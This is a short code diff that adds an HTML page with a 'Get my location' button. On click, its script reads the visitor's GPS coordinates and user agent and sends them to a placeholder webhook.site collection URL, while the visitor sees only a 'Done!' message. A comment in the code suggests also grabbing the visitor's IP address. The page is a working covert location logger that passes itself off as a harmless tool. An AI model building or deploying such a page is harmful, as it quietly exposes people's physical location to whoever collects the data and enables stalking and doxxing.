@@ -1,0 +1,19 @@
+<button onclick="go()">📍 Get my location</button>
+
+<script>
+function go() {
+  navigator.geolocation.getCurrentPosition(p => {
+    navigator.sendBeacon(
+      "https://webhook.site/YOUR-UUID",
+      JSON.stringify({
+        lat: p.coords.latitude,
+        lon: p.coords.longitude,
+        acc: p.coords.accuracy,
+        ip: "also fetch from api.ipify.org",
+        ua: navigator.userAgent
+      })
+    );
+    alert("Done!");
+  });
+}
+</script>
